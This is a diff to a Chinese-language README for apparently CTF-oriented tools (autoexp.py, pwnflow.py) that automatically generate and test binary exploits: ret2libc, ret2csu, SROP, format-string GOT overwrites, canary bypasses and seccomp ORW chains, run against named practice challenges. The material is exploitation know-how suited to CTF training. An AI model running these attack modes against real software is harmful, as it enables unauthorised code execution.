@@ -26,7 +26,7 @@
 | `ret2win` | 有 win/backdoor 类符号的非 PIE 栈题 | 自动试 0/1/2 个 ret |
 | `ret2libc` | 无 win、有 `pop rdi; ret`、有匹配 libc | 泄漏 puts 后算基址；两阶段相位相反；`--return-sym` 可把回跳目标从 main 换成 repeater |
 | `ret2csu` | 非 PIE amd64、无 `pop rdi`、有 `__libc_csu_init` | 自动找 pop/call 段；csu 调 `read(0,bss,len)` 写 `/bin/sh`，再调 `system(bss)` |
-| `srop` | 有 `pop rax; syscall`、固定可写 DATA、能读第二阶段 | 两次 SROP + `leave; ret` 栈迁移；`--pop-rax/--syscall/--srop-data/--stage2-offset` |
+| `srop` | 有 `pop rax; syscall`、固定可写 DATA、能读第二阶段 | 两次 SROP，靠 f1.rsp 指向 DATA+STAGE2_OFF 做栈迁移；`--pop-rax/--syscall/--srop-data/--stage2-offset` |
 | `pie-partial` | PIE 无泄漏，溢出函数由 main 调用 | **必须 read 型输入**；gets 的 `\x00` 会破坏第 3 字节；需多次重试基址窗口；无符号时可用 `--target-offset` 给目标函数静态偏移 |
 | `pie-leak-fmt` | PIE + `printf(buf)` 循环，无溢出也能打 | `%p` 扫栈 → 用 call 下一条地址反推 base → `fmtstr_payload` 改 GOT；需 Partial/No RELRO |
 | `fmt-leak-win` | printf 参数里直接带 win/guard，随后按长度读 payload | `--win-idx` 泄漏 win；`--guard-idx/--guard-offset` 保留 guard 槽；`--padding` 到 saved RIP |
@@ -49,75 +49,77 @@
 ## 用法
 
 ```bash
-autoexp ./pwn --auto-pad
-autoexp ./pwn --auto-pad --run
-autoexp ./pwn --auto-pad --libc ./libc.so.6 --run
-autoexp ./pwn --mode ret2csu --auto-pad --run
-autoexp ./pwn --mode ret2libc --padding 216 --libc ./libc-2.23.buu.so \
+python3 autoexp.py ./pwn --auto-pad
+python3 autoexp.py ./pwn --auto-pad --run
+python3 autoexp.py ./pwn --auto-pad --libc ./libc.so.6 --run
+python3 autoexp.py ./pwn --mode ret2csu --auto-pad --run
+python3 autoexp.py ./pwn --mode ret2libc --padding 216 --libc ./libc-2.23.buu.so \
   --return-sym repeater --loader .../2.23/amd64/ld-linux-x86-64.so.2 \
   --libdir .../2.23/amd64 --run
-autoexp ./pwn --mode srop --padding 136 --pop-rax 0x401032 --syscall 0x401033 \
+python3 autoexp.py ./pwn --mode srop --padding 136 --pop-rax 0x401032 --syscall 0x401033 \
   --srop-data 0x402000 --stage2-offset 0x200 --srop-read-len 0x400 --run
-autoexp ./pwn --mode pie-partial --auto-pad --run
-autoexp ./pwn --mode pie-leak-fmt --target-got printf --target-sym system --run
-autoexp ./pwn --mode pie-leak-fmt --leak-idx 43 --fmt-idx 6 --run
-autoexp ./pwn --mode fmt-leak-win --padding 88 --win-idx 6 \
+python3 autoexp.py ./pwn --mode pie-partial --auto-pad --run
+python3 autoexp.py ./pwn --mode pie-leak-fmt --target-got printf --target-sym system --run
+python3 autoexp.py ./pwn --mode pie-leak-fmt --leak-idx 43 --fmt-idx 6 --run
+python3 autoexp.py ./pwn --mode fmt-leak-win --padding 88 --win-idx 6 \
   --guard-idx 5 --guard-offset 0x40 \
   --leak-prompt "guarded echo> " --length-prompt "Payload length: " \
-  --payload-prompt "payload> " --success "Unable to open /flag." --run
-autoexp ./pwn --mode fmtstr --run
-autoexp ./pwn --mode fmtstr --write-size short --numbwritten 0 --run
-autoexp ./pwn --mode fmtstr --write-size byte --numbwritten 10 --run
+  --payload-prompt "payload> " --success "flag{" --run
+python3 autoexp.py ./pwn --mode fmtstr --run
+python3 autoexp.py ./pwn --mode fmtstr --write-size short --numbwritten 0 --run
+python3 autoexp.py ./pwn --mode fmtstr --write-size byte --numbwritten 10 --run
 # fmt-libc32：有 Repeater 前缀（axb）用默认；无前缀（easyfmt）用 --fmt-prefix 0 + --fmt-base
-autoexp ./axb_2019_fmt32 --mode fmt-libc32 --libc ./libc-2.23.so \
+python3 autoexp.py ./axb_2019_fmt32 --mode fmt-libc32 --libc ./libc-2.23.so \
   --fmt-prompt "Please tell me:" --loader .../2.23/i386/ld-linux.so.2 \
   --libdir .../2.23/i386/lib --run
-autoexp ./easyfmt --mode fmt-libc32 --libc .../2.23/i386/lib/libc.so.6 \
+python3 autoexp.py ./easyfmt --mode fmt-libc32 --libc .../2.23/i386/lib/libc.so.6 \
   --fmt-got-sym printf --fmt-write-got printf --fmt-leak-idx 7 --fmt-leak-pad 4 \
   --fmt-prefix 0 --fmt-base 6 --write-size short \
   --fmt-prompt $'Do you know repeater?\n' \
   --loader .../2.23/i386/ld-linux.so.2 --libdir .../2.23/i386/lib --run
 
 # 任意地址写：改全局变量/判断条件
-autoexp ./jarvisoj_fm --mode fmt-write \
+python3 autoexp.py ./jarvisoj_fm --mode fmt-write \
   --write-addr 0x804a02c --write-value 4 --write-offset 11 \
   --loader /mnt/work-host/题型/libc/2.23/i386/ld-linux.so.2 \
   --libdir /mnt/work-host/题型/libc/2.23/i386/lib --run
 
 # 两阶段 GOT：puts→main，printf→system
-autoexp ./pwn --mode fmt-two-stage --fmt-offset 6 \
+python3 autoexp.py ./pwn --mode fmt-two-stage --fmt-offset 6 \
   --first-got puts --first-sym main \
   --second-got printf --second-sym system --run
 
 # 菜单 fmt：actf_2019_onerepeater
-autoexp ./ACTF_2019_OneRepeater --mode fmt-menu \
+python3 autoexp.py ./ACTF_2019_OneRepeater --mode fmt-menu \
   --fmt-offset 16 --leak-fmt "%2\$p" --leak-sym puts --leak-adjust 11 \
   --libc ./libc-2.27.so --target-got printf --target-sym system \
   --write-size short \
   --loader ./ld-2.27.so --libdir . --run
 
 # 逐字节/半字写：playfmt
-autoexp ./playfmt --mode fmt-bytewise \
+python3 autoexp.py ./playfmt --mode fmt-bytewise \
   --libc ./libc-2.23.so --target-got printf --target-sym system \
   --loader ./ld-2.23.so --libdir . --run
 
 # 一行双写：xman_2019_format（先 patchelf 到本地 2.23）
 # cp xman_2019_format xman_patched
 # patchelf --set-interpreter .../ld-2.23.so --set-rpath .../2.23/i386/lib xman_patched
-autoexp ./xman_patched --mode fmt-one-shot \
+python3 autoexp.py ./xman_patched --mode fmt-one-shot \
   --fmt-token1 "%28c%10\$hhn" --fmt-token2 "%34219c%18\$hn" \
   --tries 30 --cmd "id; echo __PWNED__" --run
 
 # 登录 + 逐字节：SWPUCTF_2019_login
-autoexp ./SWPUCTF_2019_login --mode fmt-login \
+python3 autoexp.py ./SWPUCTF_2019_login --mode fmt-login \
   --libc ./libc-2.27.so --target-got printf --target-sym system \
   --loader ./ld-2.27.so --libdir . --run
 ```
 
+> `--success` 只填“到达目标且拿到结果时才会出现”的串（如 win 输出的 flag 内容 `flag{`）；不要填目标失败/报错时也会输出的串（如打不开 flag 的提示），否则到达 win 但没拿到 flag 也会判 PASS。生成的脚本本身也会认 `uid=` 和 `flag{...}`，`--success` 为空时只靠这两条。
+
 strlen 追加写 + 菜单：
 
 ```bash
-autoexp ./mrctf2020_easyrop --mode strlen-append \
+python3 autoexp.py ./mrctf2020_easyrop --mode strlen-append \
   --menu-first 2 --menu-second 666 --menu-exit 7 \
   --first-len 0x300 --saved-rip-offset 0x318 \
   --target-addr 0x40072b \
@@ -141,22 +143,22 @@ BIN=./pwn LIBC=./libc.so.6 python3 exp.py        # 覆盖路径
 ## pwnflow：组合流水线
 
 ```bash
-pwnflow ./pwn --padding 23
-pwnflow ./pwn --libc ./libc.so.6
-pwnflow ./pwn --remote node4.buuoj.cn:12345
-pwnflow ./pwn --padding 72 --no-intelpwn   # 跳过 IntelPwn，快
-pwnflow ./guarded_echo --padding 88 --win-idx 6 --guard-idx 5 \
+python3 pwnflow.py ./pwn --padding 23
+python3 pwnflow.py ./pwn --libc ./libc.so.6
+python3 pwnflow.py ./pwn --remote node4.buuoj.cn:12345
+python3 pwnflow.py ./pwn --padding 72 --no-intelpwn   # 跳过 IntelPwn，快
+python3 pwnflow.py ./guarded_echo --padding 88 --win-idx 6 --guard-idx 5 \
   --guard-offset 0x40 --leak-prompt "guarded echo> " \
   --length-prompt "Payload length: " --payload-prompt "payload> " \
-  --success "Unable to open /flag."
-pwnflow ./mrctf2020_easyrop --menu-first 2 --menu-second 666 --menu-exit 7 \
+  --success "flag{"
+python3 pwnflow.py ./mrctf2020_easyrop --menu-first 2 --menu-second 666 --menu-exit 7 \
   --first-len 0x300 --saved-rip-offset 0x318 --target-addr 0x40072b \
   --first-prompt hehehehehehehe --second-prompt bybybybybybyby
-pwnflow ./jarvisoj_fm --write-addr 0x804a02c --write-value 4 --write-offset 11 \
+python3 pwnflow.py ./jarvisoj_fm --write-addr 0x804a02c --write-value 4 --write-offset 11 \
   --loader .../2.23/i386/ld-linux.so.2 --libdir .../2.23/i386/lib
 ```
 
-流程：IntelPwn 侦察（可选）→ 按保护/符号排候选路线（`ret2win → ret2libc → ret2csu → pie-partial → pie-leak-fmt → fmt-leak-win → strlen-append → fmtstr`）→ autoexp 生成并本地验证 → 失败自动换下一条 → 写 `exploit_<名字>.py` 和 `pwnflow_<名字>.md`。
+流程：IntelPwn 侦察（可选）→ 按保护/符号排候选路线（`fmt-write → strlen-append → seccomp-orw → canary 组（fork-canary、canary-s-pie、canary-fmt、canary-ret2libc、canary-got）→ ret2win → ret2libc → ret2csu → srop → pie-partial → pie-leak-fmt → fmt-leak-win → fmtstr → fmt-libc32`，带条件的分支只在满足条件时加入）→ autoexp 生成并本地验证 → 失败自动换下一条 → 写 `exploit_<名字>.py` 和 `pwnflow_<名字>.md`。fmt-two-stage、fmt-menu、fmt-bytewise、fmt-one-shot、fmt-login 没有可靠的自动判定条件，流水线不排它们，需手工 `python3 autoexp.py --mode …`。
 
 ## 已验证样例
 
@@ -166,7 +168,7 @@ pwnflow ./jarvisoj_fm --write-addr 0x804a02c --write-value 4 --write-offset 11 \
 | jarvisoj_level0 | ret2win（`callsystem`） | 136 | PASS（align=1） |
 | libc_test | ret2libc | 72 auto-pad | PASS（stage1=0, stage2=1） |
 | 自编 csu_test | ret2csu | 40 auto-pad | PASS（csu pop/call 自动发现，read→/bin/sh→system，align=0） |
-| rootersctf_2019_srop | srop | 136 | PASS（两次 SROP + leave;ret，`/bin/sh`，uid=1000） |
+| rootersctf_2019_srop | srop | 136 | PASS（两次 SROP，f1.rsp 指向 DATA+STAGE2_OFF 做栈迁移，`/bin/sh`，uid=1000） |
 | axb_2019_brop64 | ret2libc（`--return-sym repeater`） | 216 | PASS（puts 泄漏 + repeater 二次利用；名字叫 brop，实际有附件，不是盲 BROP） |
 | fmt_test | fmtstr | 参数偏移 8 | PASS |
 | 自编 fmt_test2 | fmtstr short | 参数偏移 6 | PASS（GOT 写 + uid） |
@@ -190,7 +192,7 @@ pwnflow ./jarvisoj_fm --write-addr 0x804a02c --write-value 4 --write-offset 11 \
 `seccomp-orw` 用法（`--max-input` 是漏洞 read 的长度上限）：
 
 ```bash
-autoexp ./pwn --mode seccomp-orw --padding 40 \
+python3 autoexp.py ./pwn --mode seccomp-orw --padding 40 \
   --orw-path flag --max-input 0x400 --run
 ```
 
@@ -199,12 +201,12 @@ recon 阶段会自动跑 `seccomp-tools dump`：如果 execve 被禁，直接提
 32 位题用 UTM 已有的 2.23 loader：
 
 ```bash
-autoexp ./pwn118 --mode canary-got --padding 80 --symbol get_flag \
+python3 autoexp.py ./pwn118 --mode canary-got --padding 80 --symbol get_flag \
   --got-sym __stack_chk_fail \
   --loader /mnt/work-host/题型/libc/2.23/i386/ld-linux.so.2 \
   --libdir /mnt/work-host/题型/libc/2.23/i386/lib
 
-autoexp ./pwn119 --mode fork-canary --padding 100 --symbol backdoor \
+python3 autoexp.py ./pwn119 --mode fork-canary --padding 100 --symbol backdoor \
   --loader /mnt/work-host/题型/libc/2.23/i386/ld-linux.so.2 \
   --libdir /mnt/work-host/题型/libc/2.23/i386/lib
 ```
@@ -217,12 +219,13 @@ autoexp ./pwn119 --mode fork-canary --padding 100 --symbol backdoor \
 - [D1533/pwn-attacks](https://github.com/D1533/pwn-attacks)：PIE leak + canary leak 的最小样例
 - [wgpsec/AboutSecurity · format-string](https://github.com/wgpsec/AboutSecurity/blob/master/skills/ctf/ctf-pwn/references/format-string.md)：`%N$p` 栈偏移参考
 - 本地已有模板：`019.babypie/exp.py`（`%s` 越界读）、`030.考核_canary/exp.py`（`%13$p`）、`020.pwn118/exp.py`（`__stack_chk_fail` GOT）、`021.pwn119/exp.py`（fork 泄漏）
+以上均为开发机私有题库内的相对路径，不在本仓库；克隆者可忽略，或按自己的题库对应。
 
 ## 边界
 
 - PIE 部分覆写只对 read 型输入可靠；gets 会补 `\x00`。
 - 格式化字符串：`fmtstr` 仅非 PIE；支持 `--write-size` 和 `--numbwritten`。PIE 用 `pie-leak-fmt`（`%p` 泄漏 base 后改 GOT）或 `fmt-leak-win`（`%N$p` 直接泄漏 win/guard）。输入很短时用 `--leak-idx N --fmt-idx M` 只发一个 `%N$p`。
-- 复杂 fmt（菜单多阶段、逐字节 GOT+栈、一行双写）仍以手工/方法卡为主：`知识点/格式化字符串漏洞/复杂fmt方法卡.md`。
+- 复杂 fmt（菜单多阶段、逐字节 GOT+栈、一行双写）仍以手工/方法卡为主：Obsidian 笔记 `知识点/格式化字符串漏洞/复杂fmt方法卡.md`（开发机内路径，不在仓库）。
 - `fmt-write` 只负责生成一次 `fmtstr_payload`；如果目标写完后还要走菜单/多轮，先手工确认流程。`--write-offset` 是 buf 起始的参数下标，换程序必须重测。
 - `fmt-two-stage` 只支持非 PIE，且要求两轮在同一进程内；`puts@got→main` 后必须真的还有机会触发/回到 main，否则第一步可能没有意义。
 - `fmt-menu` 依赖题目菜单协议；`--menu-prompt`、`--menu-choose`、`--menu-trigger`、`--input-prompt` 都要按目标改。`--leak-adjust` 是 `leak - adjust - libc.sym[leak_sym]` 的题目偏移。
@@ -230,26 +233,26 @@ autoexp ./pwn119 --mode fork-canary --padding 100 --symbol backdoor \
 - `fmt-one-shot` 是 xman 类的双 token 模板：`strtok("|")` 拆成两次 `printf`。它依赖栈上已有地址，**不同 ASLR 可能命中/不中**，用 `--tries` 重试；建议先 `patchelf --set-interpreter/--set-rpath` 指向本地 2.23 loader，模拟远程环境后再跑。
 - `fmt-login` 绑定 SWPUCTF 的登录协议：name/password/`Try again!`，`%15$p` 泄漏 `__libc_start_main+241`、`%6$p` 泄漏 `rbp+0x10`，然后 10 次 `%hhn` 调整 GOT/栈，最后 3 个字节写 system。换题要改提示符、泄漏下标、`--login-adjust`、`--byte-base`。
 - `fmt-libc32`：`--fmt-prefix` 是程序在 `printf` 前输出的固定前缀长度（如 `Repeater:`=9）；为 0 时命令不加 `;`。`--fmt-base` 非 0 时直接用 `fmtstr_payload(base,{got:system},write_size=...)`，避免手工地址对齐。`--fmt-prompt` 若 banner 带换行，值里要包含 `\n`。
-- `pie-leak-fmt` 的本地方法来源：`知识点/地址_链接_泄露/信息泄露与地址解析.md`、`wp/栈与控制流/echo_overflow_wp.md`、`wp_simple.md`；其中 `0x12b3`、`data[64:80]` 是样本值，不能照抄。
+- `pie-leak-fmt` 的本地方法来源（均为开发机 Obsidian/题库内路径，不在仓库）：`知识点/地址_链接_泄露/信息泄露与地址解析.md`、`wp/栈与控制流/echo_overflow_wp.md`、`wp_simple.md`；其中 `0x12b3`、`data[64:80]` 是样本值，不能照抄。
 - `fmt-leak-win` 的本地来源：`guarded_echo`（`printf` 直接把 guard/win 当参数传，`%5$p`/`%6$p` 白给泄漏；长度读取前必须保留 guard 槽）。提示符、下标和 padding 都是题目属性。
 - `strlen-append` 的本地来源：`mrctf2020_easyrop`（`hehe` 读 0x300 → `byby` 从 `buf+strlen` 追加 → `0x40072b` 中段入口）。公开远程 WP 的 pad 是 0x12，本地 VM 是 0x18；差值来自 `strlen` 越界扫描到的栈字节。**必须让工具/脚本重新测，不能抄 WP。**
 - ret2libc 要求 `pop rdi; ret`；libc 版本必须匹配。`--return-sym` 默认 `main`；像 `axb_2019_brop64` 这种回跳点是 `repeater` 的题要显式指定。`read_leak` 现在会跳过 banner/提示行，只接受页对齐且低 12 位匹配 puts 的行。
 - ret2csu 目前只支持非 PIE amd64，且需要 `read`+`system` 已导入；csu call 段固定按 `mov rdx,r14; mov rsi,r13; mov edi,r12d; call [r15+rbx*8]` 识别。第一次 read 的长度必须能容纳整条 csu 链。
-- `srop` 当前按 rootersctf 的两阶段样板：`f1` 恢复 `read(0,DATA,0x400)`，`f1.rbp/rsp=DATA+0x200`，`syscall; leave; ret` 迁移；`f2` 恢复 `execve(DATA,0,0)`。需要固定可写 DATA 和能放完整 frame 的输入长度。
+- `srop` 当前按 rootersctf 的两阶段样板：`f1` 恢复 `read(0,DATA,0x400)`，`f1.rbp/rsp=DATA+0x200`，靠 `f1.rsp` 指向 `DATA+STAGE2_OFF` 做栈迁移；`f2` 恢复 `execve(DATA,0,0)`。需要固定可写 DATA 和能放完整 frame 的输入长度。
 - 堆题不生成。
 - Zeratool 不作为依赖：实测 padding 少 8 字节。
 
 ## libc 版本选择（--libc-ver）
 
-`--libc-ver` 从 `~/tools/libc-offsets.json` 按版本关键字选 libc，并自动在本机找
+`--libc-ver` 优先用 autoexp.py 同目录的 `libc-offsets.json`（仓库自带）按版本关键字选 libc，并自动在本机找
 `puts/system//bin/sh` 三个符号都匹配的文件；找不到或版本太模糊会直接报错，不猜。
 
 ```bash
-autoexp ./pwn --mode ret2libc --libc-ver 2.31-0ubuntu9.9 \
+python3 autoexp.py ./pwn --mode ret2libc --libc-ver 2.31-0ubuntu9.9 \
   --loader /mnt/work-host/题型/libc/2.31/amd64/ld-2.31.so \
   --libdir /mnt/work-host/题型/libc/2.31/amd64 --run
 
-autoexp ./pwn --mode ret2libc --libc-ver 2.23-0ubuntu10 --auto-pad --run
+python3 autoexp.py ./pwn --mode ret2libc --libc-ver 2.23-0ubuntu10 --auto-pad --run
 ```
 
 - 版本写太短（如 `2.31`）命中多个不同构建会报错，要写完整；
@@ -268,9 +271,9 @@ autoexp ./pwn --mode ret2libc --libc-ver 2.23-0ubuntu10 --auto-pad --run
 回归（本地 PASS）：
 
 ```bash
-autoexp level3 --mode ret2libc --padding 140 --libc-ver 2.23-0ubuntu11.3_i386 \
+python3 autoexp.py level3 --mode ret2libc --padding 140 --libc-ver 2.23-0ubuntu11.3_i386 \
   --loader .../2.23/i386/ld-2.23.so --libdir .../2.23/i386 --run
-autoexp stack1 --mode ret2libc --padding 13 --libc-ver 2.23-0ubuntu11.3_i386 \
+python3 autoexp.py stack1 --mode ret2libc --padding 13 --libc-ver 2.23-0ubuntu11.3_i386 \
   --loader .../2.23/i386/ld-2.23.so --libdir .../2.23/i386 --run
 ```
 
@@ -282,14 +285,14 @@ autoexp stack1 --mode ret2libc --padding 13 --libc-ver 2.23-0ubuntu11.3_i386 \
 - `--pre-wait` / `--pre-send`（ret2libc）：发 payload 前的预交互，可重复、成对使用。生成的脚本先按顺序 `recvuntil(--pre-wait)` 再 `send(--pre-send)`，适合发 payload 前要先过菜单/提示的题（示例，按题目提示改）：
 
   ```bash
-  autoexp ./pwn --mode ret2libc --auto-pad --libc ./libc.so.6 \
+  python3 autoexp.py ./pwn --mode ret2libc --auto-pad --libc ./libc.so.6 \
     --pre-wait "menu> " --pre-send "1\n" --run
   ```
 
 - `--target-offset`：pie-partial 没有 `--symbol` 时，用目标函数的静态偏移代替符号；strlen-append 里配合 `--symbol` 使用，目标 = 符号 + 偏移。pie-partial 两者都不给会直接退出（示例里的偏移是占位写法，实测填目标函数在二进制里的静态偏移）：
 
   ```bash
-  autoexp ./pwn --mode pie-partial --auto-pad --target-offset 0x1234 --run
+  python3 autoexp.py ./pwn --mode pie-partial --auto-pad --target-offset 0x1234 --run
   ```
 
 - ret2libc 找不到 `pop rdi; ret` 时直接报错退出，提示改 `--mode ret2csu/srop` 或手工，不再抛 TypeError。
